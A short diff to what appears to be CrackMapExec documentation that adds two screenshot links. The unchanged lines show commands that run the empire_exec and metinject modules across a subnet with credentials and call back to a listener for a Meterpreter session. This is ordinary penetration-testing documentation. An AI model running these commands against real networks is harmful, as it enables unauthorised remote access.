@@ -54,6 +54,9 @@ password=abc123
 #~ crackmapexec 192.168.10.0/24 -u username -p password -M empire_exec -o LISTENER=test
 ```
 
+![image](https://user-images.githubusercontent.com/5891788/80817181-3dd4bf80-8bd1-11ea-8922-d764eda7fafc.png)
+
+
 # Meterpreter
 
 We can use the ```metinject``` module launch a meterpreter using [Invoke-MetasploitPayload](https://github.com/jaredhaight/Invoke-MetasploitPayload) ```Invoke-MetasploitPayload.ps1``` script.
@@ -102,6 +105,8 @@ msf exploit(web_delivery) > run -j
 ```
 #~ crackmapexec 192.168.10.0/24 -u username -p password -M metinject -o LHOST=192.168.10.3 LPORT=8443 RAND=eYEssEwv2D
 ```
+
+![image](https://user-images.githubusercontent.com/5891788/80824508-dcb3e880-8bde-11ea-8b5c-5fd2cdbd7413.png)
 
 ===
 
